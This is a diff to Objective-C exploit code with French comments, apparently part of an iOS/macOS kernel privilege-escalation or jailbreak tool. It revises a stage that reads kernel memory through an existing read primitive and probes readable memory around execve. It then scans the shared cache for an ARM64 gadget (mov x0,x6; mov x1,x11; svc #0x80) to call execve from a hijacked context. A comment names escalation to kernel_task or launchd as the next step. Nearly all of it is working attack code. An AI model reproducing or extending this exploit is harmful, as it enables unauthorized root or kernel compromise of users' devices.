@@ -1938,7 +1938,7 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         uint64_t slide = info.kernelSlide;
         mach_port_t selfThreadName = mach_thread_self();
         [self writeRunLog:[NSString stringWithFormat:
-            @"B1b_SYNC v191 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
+            @"B1b_SYNC v192 slide=%#llx selfpid=%d thread_name=%u tro=%#lx "
             @"chunk=%ld",
             slide, getpid(), (unsigned)selfThreadName, troOffset, troChunk]];
 
@@ -2014,68 +2014,77 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
             goto b1b_done;
         }
 
-        // ===== S28 (v191): recherche du gadget execve dans le cache partage =====
+        // ===== S29 (v192): scan du cache, avec sonde de la zone lisible =====
         //
-        // v189 : le noyau ecrase x0/x1/x2 au moment du saut.  Nos ecritures dans
-        // le cadre sont ignorees, donc execve recoit sa propre adresse comme
-        // chemin.  Il faut un gadget qui lise x6 (chemin) et x11 (argv) -- les
-        // registres que le noyau ne touche pas -- et appelle execve.
+        // v191 : la premiere lecture a 0x180000000+slide a echoue, donc le scan
+        // n'a rien parcouru.  L'adresse du cache n'est pas celle qu'on croyait.
         //
-        // Le gadget du fork (0x187f4c520 non glisse) n'existe pas dans notre
-        // cache.  On le cherche donc : on scanne le cache partage, qui est mape
-        // dans notre processus, et on retient les sequences qui contiennent
-        //   mov x0, x6      = 0xaa0603e0
-        //   mov x1, x11     = 0xaa0b03e1
-        //   svc #0x80       = 0xd4000001
-        // dans un rayon de 8 instructions.
+        // On part d'une adresse qu'on SAIT lisible : notre execve, lu avec
+        // succes en v176.  On sonde ensuite une grille autour, pour trouver la
+        // zone contigue lisible, puis on la scanne.
         //
-        // Lecture par vm_read_overwrite : jamais de dereferencement d'une adresse
-        // non mapee, donc aucun risque de crash.
+        // Le motif cherche : mov x0,x6 (0xaa0603e0) + mov x1,x11 (0xaa0b03e1)
+        // + svc #0x80 (0xd4000001) dans un rayon de 8 instructions.
         {
-            uint32_t slide = 0;
-            krw_kreadbuf(task + 0x644, &slide, sizeof(slide));
-            b1bOps++;
-            uint64_t cacheBase = 0x180000000ULL + (uint64_t)slide;
+            void *ex = dlsym(RTLD_DEFAULT, "execve");
+            uint64_t exAddr = ((uint64_t)(uintptr_t)ex) & 0x7fffffffffULL;
+            [self writeRunLog:[NSString stringWithFormat:
+                @"S29_EXECVE addr=%#llx", exAddr]];
 
-            // borne du cache : on s'arrete au premier echec de lecture
-            uint64_t chunk = 0x100000ULL;   // 1 Mo
-            uint64_t limit = 0xC0000000ULL; // 3 Go
+            // 1) sonde : quelles adresses sont lisibles ?
+            int64_t probes[] = {
+                -(int64_t)0xC0000000, -(int64_t)0x80000000,
+                -(int64_t)0x40000000, -(int64_t)0x20000000,
+                -(int64_t)0x10000000, 0,
+                (int64_t)0x10000000, (int64_t)0x20000000,
+                (int64_t)0x40000000, (int64_t)0x80000000};
+            uint8_t probe[4096];
+            for (int i = 0; i < 10; i++) {
+                uint64_t addr = (uint64_t)((int64_t)exAddr + probes[i]);
+                vm_size_t got = 0;
+                kern_return_t kr = vm_read_overwrite(
+                    mach_task_self(), (vm_address_t)addr, sizeof(probe),
+                    (vm_offset_t)probe, &got);
+                [self writeRunLog:[NSString stringWithFormat:
+                    @"S29_PROBE delta=%#llx addr=%#llx kr=%d octets=%lu",
+                    (long long)probes[i], addr, kr, (unsigned long)got]];
+            }
+
+            // 2) scan : on part d'execve et on remonte tant que c'est lisible
+            uint64_t chunk = 0x100000ULL;
+            uint64_t start = exAddr & ~(chunk - 1);
             uint64_t scanned = 0;
             int nFound = 0;
-
             uint8_t *buf = (uint8_t *)malloc(chunk);
             if (buf) {
-                for (uint64_t off = 0; off < limit && nFound < 12; off += chunk) {
+                // d'abord vers le bas
+                for (uint64_t off = 0; off < 0xC0000000ULL && nFound < 12;
+                     off += chunk) {
+                    uint64_t addr = start - off - chunk;
                     vm_size_t got = 0;
                     kern_return_t kr = vm_read_overwrite(
-                        mach_task_self(), (vm_address_t)(cacheBase + off),
-                        chunk, (vm_offset_t)buf, &got);
-                    if (kr != KERN_SUCCESS || got < chunk) break;
+                        mach_task_self(), (vm_address_t)addr, chunk,
+                        (vm_offset_t)buf, &got);
+                    if (kr != KERN_SUCCESS || got < chunk) {
+                        [self writeRunLog:[NSString stringWithFormat:
+                            @"S29_BAS arret a %#llx kr=%d", addr, kr]];
+                        break;
+                    }
                     scanned += chunk;
-
                     for (uint64_t i = 0; i + 32 <= chunk; i += 4) {
-                        uint32_t w0, w1, w2, w3, w4, w5, w6, w7;
-                        memcpy(&w0, buf + i, 4);
-                        if (w0 != 0xaa0603e0U) continue;
-                        memcpy(&w1, buf + i + 4, 4);
-                        memcpy(&w2, buf + i + 8, 4);
-                        memcpy(&w3, buf + i + 12, 4);
-                        memcpy(&w4, buf + i + 16, 4);
-                        memcpy(&w5, buf + i + 20, 4);
-                        memcpy(&w6, buf + i + 24, 4);
-                        memcpy(&w7, buf + i + 28, 4);
-                        uint32_t w[8] = {w0, w1, w2, w3, w4, w5, w6, w7};
+                        uint32_t w[8];
+                        memcpy(w, buf + i, 32);
+                        if (w[0] != 0xaa0603e0U) continue;
                         int hasSvc = 0, hasX1 = 0;
                         for (int k = 0; k < 8; k++) {
                             if (w[k] == 0xd4000001U) hasSvc = 1;
                             if (w[k] == 0xaa0b03e1U) hasX1 = 1;
                         }
                         if (hasSvc && hasX1) {
-                            uint64_t addr = cacheBase + off + i;
                             [self writeRunLog:[NSString stringWithFormat:
-                                @"S28_GADGET addr=%#llx insns=%08x %08x "
+                                @"S29_GADGET addr=%#llx insns=%08x %08x "
                                 @"%08x %08x %08x %08x %08x %08x",
-                                addr, w[0], w[1], w[2], w[3], w[4], w[5],
+                                addr + i, w[0], w[1], w[2], w[3], w[4], w[5],
                                 w[6], w[7]]];
                             nFound++;
                             if (nFound >= 12) break;
@@ -2085,15 +2094,15 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                 free(buf);
             }
             [self writeRunLog:[NSString stringWithFormat:
-                @"S28_RESULT base=%#llx scanne=%#llx candidats=%d ops=%d",
-                cacheBase, scanned, nFound, b1bOps]];
+                @"S29_RESULT scanne=%#llx candidats=%d ops=%d",
+                scanned, nFound, b1bOps]];
         }
     b1b_done:;
     } else {
         [self writeRunLog:@"B1b_SYNC SKIP no proc/ucred or no f2b"];
     }
     [self append:[NSString stringWithFormat:
-        @"B1b v191: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
+        @"B1b v192: space=%#llx tbl=%#llx free=%d ltPort=%#llx ops=%d",
         ipcSpace, ipcTable, freeIdx, launchdPort, b1bOps]];
 
     // B2: Choose escalation target (kernel_task PID 0 preferred, launchd PID 1 fallback)
